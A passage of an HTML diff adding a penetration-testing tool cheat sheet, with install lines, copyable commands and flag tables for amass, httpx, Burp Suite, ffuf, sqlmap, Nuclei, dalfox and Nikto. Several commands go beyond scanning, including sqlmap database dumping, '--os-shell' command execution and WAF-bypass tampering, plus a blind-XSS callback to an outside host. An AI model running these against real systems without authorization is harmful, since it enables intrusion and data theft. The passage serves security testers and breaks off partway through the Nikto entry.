+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// With IP &mdash; Include resolved IP addresses</span>
+<span class="cmd-line">amass enum -d target.com -ip</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">-passive</td><td class="flag-desc"><b>Passive only</b> &mdash; External APIs, no DNS queries</td></tr><tr><td class="flag-name">-active</td><td class="flag-desc"><b>Active</b> &mdash; DNS queries + zone transfers</td></tr><tr><td class="flag-name">-brute</td><td class="flag-desc"><b>Brute force</b> &mdash; Dictionary-based DNS enumeration</td></tr><tr><td class="flag-name">-w</td><td class="flag-desc"><b>Wordlist</b> &mdash; Custom subdomain wordlist</td></tr><tr><td class="flag-name">-ip</td><td class="flag-desc"><b>Show IPs</b> &mdash; Include IP addresses in output</td></tr><tr><td class="flag-name">-o</td><td class="flag-desc"><b>Output</b> &mdash; Save to file</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://github.com/owasp-amass/amass" target="_blank" rel="noopener noreferrer">https://github.com/owasp-amass/amass</a></li></ul>
+  </div>
+</div>
+<div class="tool-card" data-cat="Recon" id="t5">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">05</div>
+    <div class="tool-info">
+      <div class="tool-name">httpx <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(Fast HTTP Probing)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-active">Active</span>
+        <span class="badge b-web">Web</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">Takes a list of subdomains and probes for live HTTP/HTTPS services. Returns status codes, titles, technologies, server headers. Essential pipeline step.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">go install -v github.com/projectdiscovery/httpx/cmd/httpx@latest</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Basic probe &mdash; Check which subdomains are alive</span>
+<span class="cmd-line">httpx -l subs.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Status + title &mdash; Show HTTP status and page title</span>
+<span class="cmd-line">httpx -l subs.txt -status-code -title</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Tech detection &mdash; Detect CMS, frameworks, WAF</span>
+<span class="cmd-line">httpx -l subs.txt -tech-detect</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Full recon &mdash; Full info per host</span>
+<span class="cmd-line">httpx -l subs.txt -status-code -title -tech-detect -server</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Screenshots &mdash; Take screenshot of each host</span>
+<span class="cmd-line">httpx -l subs.txt -screenshot</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// JSON output &mdash; JSON format for processing</span>
+<span class="cmd-line">httpx -l subs.txt -json -o live.json</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Full pipeline &mdash; One-liner</span>
+<span class="cmd-line">subfinder -d target.com -silent | httpx -status-code -title -tech-detect</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">-l</td><td class="flag-desc"><b>Input list</b> &mdash; File of hosts to probe</td></tr><tr><td class="flag-name">-status-code</td><td class="flag-desc"><b>Status code</b> &mdash; Show HTTP status</td></tr><tr><td class="flag-name">-title</td><td class="flag-desc"><b>Page title</b> &mdash; Extract HTML title</td></tr><tr><td class="flag-name">-tech-detect</td><td class="flag-desc"><b>Technology</b> &mdash; Identify CMS / framework / WAF</td></tr><tr><td class="flag-name">-server</td><td class="flag-desc"><b>Server header</b> &mdash; Show Server response header</td></tr><tr><td class="flag-name">-screenshot</td><td class="flag-desc"><b>Screenshot</b> &mdash; Capture visual screenshot</td></tr><tr><td class="flag-name">-json</td><td class="flag-desc"><b>JSON output</b> &mdash; Structured JSON for parsing</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://github.com/projectdiscovery/httpx" target="_blank" rel="noopener noreferrer">https://github.com/projectdiscovery/httpx</a></li></ul>
+  </div>
+</div>
+</div>
+<div class="cat-section" data-cat="Web Testing">
+  <div class="cat-header" style="background:linear-gradient(90deg,rgba(0,0,0,.35),transparent);border-left:3px solid #ff8c00">
+    <span class="cat-icon">&#127760;</span>
+    <span class="cat-title" style="color:#ff8c00">Web Testing</span>
+    <span class="cat-count">6 tools</span>
+  </div>
+  <div class="tool-card" data-cat="Web Testing" id="t6">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">06</div>
+    <div class="tool-info">
+      <div class="tool-name">Burp Suite <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(Web Security Testing Platform)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-both">Both</span>
+        <span class="badge b-web">Web</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">Most-used web security testing platform. Intercepts HTTP/HTTPS, modifies requests, scans for vulns, and provides tools for manual and automated web testing.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">https://portswigger.net/burp/communitydownload  (Community = free)</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Proxy setup &mdash; Route all browser traffic through Burp</span>
+<span class="cmd-line">Set browser proxy: 127.0.0.1:8080</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Install CA cert &mdash; Required for HTTPS interception</span>
+<span class="cmd-line">Browse to http://burp then download CA cert</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Send to Intruder &mdash; Brute force / fuzzing</span>
+<span class="cmd-line">Right-click request &gt; Send to Intruder &gt; set positions &gt; load wordlist &gt; Attack</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Send to Repeater &mdash; Manually replay and modify requests</span>
+<span class="cmd-line">Right-click &gt; Send to Repeater &gt; Ctrl+R</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Burp Collaborator &mdash; Detect blind SSRF / XXE / OOB SQLi</span>
+<span class="cmd-line">Use Collaborator payload in injection points</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Match and Replace &mdash; Auto-modify all passing requests/responses</span>
+<span class="cmd-line">Proxy &gt; Options &gt; Match and Replace</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Turbo Intruder &mdash; High-speed fuzzing and race conditions</span>
+<span class="cmd-line">Extensions &gt; BApp Store &gt; Turbo Intruder</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Active scan (Pro) &mdash; Automated vuln discovery (Pro only)</span>
+<span class="cmd-line">Right-click &gt; Scan &gt; Active scan</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">Scope</td><td class="flag-desc"><b>Target scope</b> &mdash; Define which hosts Burp focuses on in Target &gt; Scope</td></tr><tr><td class="flag-name">Intercept</td><td class="flag-desc"><b>On/Off</b> &mdash; Toggle request interception in Proxy tab</td></tr><tr><td class="flag-name">Intruder positions</td><td class="flag-desc"><b>Mark §§</b> &mdash; Mark injection points with § delimiters</td></tr><tr><td class="flag-name">Attack types</td><td class="flag-desc"><b>Sniper/Pitchfork/Cluster bomb</b> &mdash; Different payload combination modes</td></tr><tr><td class="flag-name">Grep Match</td><td class="flag-desc"><b>Response match</b> &mdash; Flag responses containing specific strings</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://portswigger.net/burp/documentation" target="_blank" rel="noopener noreferrer">https://portswigger.net/burp/documentation</a></li><li><a href="https://portswigger.net/web-security" target="_blank" rel="noopener noreferrer">https://portswigger.net/web-security</a></li></ul>
+  </div>
+</div>
+<div class="tool-card" data-cat="Web Testing" id="t7">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">07</div>
+    <div class="tool-info">
+      <div class="tool-name">ffuf <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(Fuzz Faster U Fool)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-active">Active</span>
+        <span class="badge b-web">Web</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">Blazing-fast web fuzzer for directory busting, parameter discovery, subdomain enumeration, and virtual host discovery. Highly customizable.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">go install github.com/ffuf/ffuf/v2@latest</span><span class="install-pill">sudo apt install ffuf</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Directory fuzz &mdash; Fuzz directories</span>
+<span class="cmd-line">ffuf -u https://target.com/FUZZ -w /usr/share/wordlists/dirb/common.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// File extensions &mdash; Add extensions</span>
+<span class="cmd-line">ffuf -u https://target.com/FUZZ -w wordlist.txt -e .php,.txt,.bak</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Filter 404s &mdash; -fc = filter status code</span>
+<span class="cmd-line">-fc 404 flag: ffuf -u https://target.com/FUZZ -w wordlist.txt -fc 404</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// POST fuzzing &mdash; Fuzz POST param</span>
+<span class="cmd-line">ffuf -u https://target.com/login -X POST -d 'user=FUZZ&amp;pass=test' -w users.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Header fuzzing &mdash; Fuzz HTTP headers</span>
+<span class="cmd-line">ffuf -u https://target.com/ -H 'X-Forwarded-For: FUZZ' -w ips.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// VHost enum &mdash; Virtual host discovery</span>
+<span class="cmd-line">ffuf -u https://FUZZ.target.com -H 'Host: FUZZ.target.com' -w subs.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Rate limit &mdash; Limit request rate</span>
+<span class="cmd-line">ffuf -u https://target.com/FUZZ -w wordlist.txt -rate 50</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Recursive &mdash; Recurse into dirs</span>
+<span class="cmd-line">ffuf -u https://target.com/FUZZ -w wordlist.txt -recursion -recursion-depth 2</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">-u</td><td class="flag-desc"><b>URL</b> &mdash; Target URL. FUZZ = injection point</td></tr><tr><td class="flag-name">-w</td><td class="flag-desc"><b>Wordlist</b> &mdash; Path to wordlist file</td></tr><tr><td class="flag-name">-fc</td><td class="flag-desc"><b>Filter code</b> &mdash; Hide responses with this status code</td></tr><tr><td class="flag-name">-mc</td><td class="flag-desc"><b>Match code</b> &mdash; Only show these status codes</td></tr><tr><td class="flag-name">-fs</td><td class="flag-desc"><b>Filter size</b> &mdash; Hide responses of this byte size</td></tr><tr><td class="flag-name">-e</td><td class="flag-desc"><b>Extensions</b> &mdash; Append: -e .php,.html,.bak</td></tr><tr><td class="flag-name">-X</td><td class="flag-desc"><b>Method</b> &mdash; HTTP method: POST, PUT, DELETE</td></tr><tr><td class="flag-name">-d</td><td class="flag-desc"><b>POST data</b> &mdash; Request body data</td></tr><tr><td class="flag-name">-H</td><td class="flag-desc"><b>Header</b> &mdash; Custom header: -H 'Authorization: Bearer TOKEN'</td></tr><tr><td class="flag-name">-rate</td><td class="flag-desc"><b>Rate</b> &mdash; Max requests per second</td></tr><tr><td class="flag-name">-recursion</td><td class="flag-desc"><b>Recurse</b> &mdash; Auto-recurse into found directories</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://github.com/ffuf/ffuf" target="_blank" rel="noopener noreferrer">https://github.com/ffuf/ffuf</a></li></ul>
+  </div>
+</div>
+<div class="tool-card" data-cat="Web Testing" id="t8">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">08</div>
+    <div class="tool-info">
+      <div class="tool-name">sqlmap <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(Automatic SQL Injection)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-active">Active</span>
+        <span class="badge b-web">Web</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">Fully automated SQL injection detection and exploitation. Supports MySQL, MSSQL, PostgreSQL, Oracle, SQLite. Can dump DBs, read/write files, get OS shell.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">sudo apt install sqlmap</span><span class="install-pill">git clone --depth 1 https://github.com/sqlmapproject/sqlmap.git</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Test single URL &mdash; Test URL parameter for SQLi</span>
+<span class="cmd-line">sqlmap -u 'https://target.com/item?id=1'</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// List databases &mdash; Enumerate all databases</span>
+<span class="cmd-line">sqlmap -u 'https://target.com/item?id=1' --dbs</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// List tables &mdash; Tables in a DB</span>
+<span class="cmd-line">sqlmap -u 'https://target.com/item?id=1' -D dbname --tables</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Dump table &mdash; Dump full table</span>
+<span class="cmd-line">sqlmap -u 'https://target.com/item?id=1' -D dbname -T users --dump</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// From Burp request &mdash; Load saved Burp request file</span>
+<span class="cmd-line">sqlmap -r request.txt --level=5 --risk=3</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// POST parameter &mdash; Test POST param</span>
+<span class="cmd-line">sqlmap -u 'https://target.com/login' --data='user=a&amp;pass=b' -p user</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Cookie injection &mdash; Inject via cookie</span>
+<span class="cmd-line">sqlmap -u 'https://target.com/' --cookie='sess=INJECT' -p sess</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// WAF bypass &mdash; Use tamper scripts</span>
+<span class="cmd-line">sqlmap -u 'https://target.com/?id=1' --tamper=space2comment,randomcase</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Batch mode &mdash; Auto-answer all prompts</span>
+<span class="cmd-line">sqlmap -u 'https://target.com/?id=1' --batch --dbs</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// OS shell &mdash; Attempt OS command execution</span>
+<span class="cmd-line">sqlmap -u 'https://target.com/?id=1' --os-shell</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">-u</td><td class="flag-desc"><b>URL</b> &mdash; Target URL with parameter</td></tr><tr><td class="flag-name">-r</td><td class="flag-desc"><b>Request file</b> &mdash; Raw HTTP request from Burp</td></tr><tr><td class="flag-name">-p</td><td class="flag-desc"><b>Parameter</b> &mdash; Which parameter to test</td></tr><tr><td class="flag-name">--data</td><td class="flag-desc"><b>POST body</b> &mdash; POST request body</td></tr><tr><td class="flag-name">--dbs</td><td class="flag-desc"><b>List DBs</b> &mdash; Enumerate all databases</td></tr><tr><td class="flag-name">-D / -T</td><td class="flag-desc"><b>DB/Table</b> &mdash; Target specific database and table</td></tr><tr><td class="flag-name">--dump</td><td class="flag-desc"><b>Dump data</b> &mdash; Extract table records</td></tr><tr><td class="flag-name">--level</td><td class="flag-desc"><b>Test depth</b> &mdash; 1-5: higher = test more vectors (cookies at 3+)</td></tr><tr><td class="flag-name">--risk</td><td class="flag-desc"><b>Risk level</b> &mdash; 1-3: higher = more destructive payloads</td></tr><tr><td class="flag-name">--tamper</td><td class="flag-desc"><b>WAF bypass</b> &mdash; Obfuscation scripts: space2comment, randomcase, etc.</td></tr><tr><td class="flag-name">--batch</td><td class="flag-desc"><b>No prompts</b> &mdash; Accept all defaults without interaction</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://github.com/sqlmapproject/sqlmap" target="_blank" rel="noopener noreferrer">https://github.com/sqlmapproject/sqlmap</a></li><li><a href="https://sqlmap.org" target="_blank" rel="noopener noreferrer">https://sqlmap.org</a></li></ul>
+  </div>
+</div>
+<div class="tool-card" data-cat="Web Testing" id="t9">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">09</div>
+    <div class="tool-info">
+      <div class="tool-name">Nuclei <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(Template-Based Vulnerability Scanner)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-active">Active</span>
+        <span class="badge b-web">Web</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">Fast vulnerability scanner using 7000+ YAML community templates. Covers CVEs, misconfigs, exposed panels, and tech detection. Fits perfectly in recon pipelines.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">go install -v github.com/projectdiscovery/nuclei/v3/cmd/nuclei@latest</span><span class="install-pill">nuclei -update-templates</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Scan single URL &mdash; Run all default templates</span>
+<span class="cmd-line">nuclei -u https://target.com</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// From list &mdash; Scan URLs from file</span>
+<span class="cmd-line">nuclei -l urls.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// By severity &mdash; Only critical and high severity</span>
+<span class="cmd-line">nuclei -u https://target.com -s critical,high</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// By tags &mdash; Templates matching these tags</span>
+<span class="cmd-line">nuclei -u https://target.com -tags cve,sqli,xss</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Specific CVE &mdash; Single CVE check</span>
+<span class="cmd-line">nuclei -u https://target.com -t cves/2021/CVE-2021-44228.yaml</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Misconfig scan &mdash; Misconfiguration templates</span>
+<span class="cmd-line">nuclei -u https://target.com -t misconfiguration/</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Exposures scan &mdash; Exposed files and admin panels</span>
+<span class="cmd-line">nuclei -u https://target.com -t exposures/</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Tech detection &mdash; Fingerprint tech stack</span>
+<span class="cmd-line">nuclei -u https://target.com -t technologies/</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Full pipeline &mdash; Complete recon chain</span>
+<span class="cmd-line">subfinder -d target.com -silent | httpx -silent | nuclei -t cves/</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Rate control &mdash; -c = concurrency, -rate-limit = req/sec</span>
+<span class="cmd-line">nuclei -l urls.txt -rate-limit 50 -c 10</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">-u</td><td class="flag-desc"><b>URL</b> &mdash; Single target URL</td></tr><tr><td class="flag-name">-l</td><td class="flag-desc"><b>URL list</b> &mdash; File of URLs</td></tr><tr><td class="flag-name">-t</td><td class="flag-desc"><b>Templates</b> &mdash; Template path or directory</td></tr><tr><td class="flag-name">-s</td><td class="flag-desc"><b>Severity</b> &mdash; info / low / medium / high / critical</td></tr><tr><td class="flag-name">-tags</td><td class="flag-desc"><b>Tags</b> &mdash; Filter by template tags</td></tr><tr><td class="flag-name">-c</td><td class="flag-desc"><b>Concurrency</b> &mdash; Parallel goroutines</td></tr><tr><td class="flag-name">-rate-limit</td><td class="flag-desc"><b>Rate</b> &mdash; Max requests per second</td></tr><tr><td class="flag-name">-j</td><td class="flag-desc"><b>JSON output</b> &mdash; Output in JSON format</td></tr><tr><td class="flag-name">-update-templates</td><td class="flag-desc"><b>Update</b> &mdash; Download latest templates</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://github.com/projectdiscovery/nuclei" target="_blank" rel="noopener noreferrer">https://github.com/projectdiscovery/nuclei</a></li><li><a href="https://nuclei.projectdiscovery.io" target="_blank" rel="noopener noreferrer">https://nuclei.projectdiscovery.io</a></li></ul>
+  </div>
+</div>
+<div class="tool-card" data-cat="Web Testing" id="t10">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">10</div>
+    <div class="tool-info">
+      <div class="tool-name">dalfox <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(XSS Parameter Scanner)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-active">Active</span>
+        <span class="badge b-web">Web</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">Fast XSS scanner with smart payload selection, WAF detection, and DOM analysis. Tests reflected, DOM, and blind XSS.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">go install github.com/hahwul/dalfox/v2@latest</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Scan URL &mdash; Scan URL for XSS</span>
+<span class="cmd-line">dalfox url 'https://target.com/search?q=test'</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// From file &mdash; Scan URLs from file</span>
+<span class="cmd-line">dalfox file urls.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Pipe mode &mdash; Accept from stdin</span>
+<span class="cmd-line">echo 'https://target.com/?q=test' | dalfox pipe</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Blind XSS &mdash; Blind XSS callback</span>
+<span class="cmd-line">dalfox url 'https://target.com/?q=test' -b 'https://xsshunter.com/x'</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// WAF bypass &mdash; WAF evasion mode</span>
+<span class="cmd-line">dalfox url 'https://target.com/?q=test' --waf-evasion</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Custom payload &mdash; Custom payload file</span>
+<span class="cmd-line">dalfox url 'https://target.com/?q=test' --custom-payload pl.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// With headers &mdash; Authenticated request</span>
+<span class="cmd-line">dalfox url 'https://target.com/' -H 'Cookie: session=abc'</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">-b</td><td class="flag-desc"><b>Blind callback</b> &mdash; URL for blind XSS callback notification</td></tr><tr><td class="flag-name">-H</td><td class="flag-desc"><b>Header</b> &mdash; Custom HTTP header</td></tr><tr><td class="flag-name">--waf-evasion</td><td class="flag-desc"><b>WAF bypass</b> &mdash; Enable WAF evasion techniques</td></tr><tr><td class="flag-name">--custom-payload</td><td class="flag-desc"><b>Payload file</b> &mdash; Custom XSS payload list</td></tr><tr><td class="flag-name">--only-discovery</td><td class="flag-desc"><b>Discovery only</b> &mdash; Find parameters, no injection</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://github.com/hahwul/dalfox" target="_blank" rel="noopener noreferrer">https://github.com/hahwul/dalfox</a></li></ul>
+  </div>
+</div>
+<div class="tool-card" data-cat="Web Testing" id="t11">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">11</div>
+    <div class="tool-info">
+      <div class="tool-name">Nikto <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(Web Server Vulnerability Scanner)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-active">Active</span>
+        <span class="badge b-web">Web</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">Checks for dangerous files, outdated software, version-specific issues, and misconfigurations. Fast first-pass web server scanner.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">sudo apt install nikto</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Basic scan &mdash; Full default scan</span>
+<span class="cmd-line">nikto -h https://target.com</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Custom port &mdash; Scan non-standard port</span>
+<span class="cmd-line">nikto -h target.com -p 8080</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Force SSL &mdash; Force HTTPS</span>
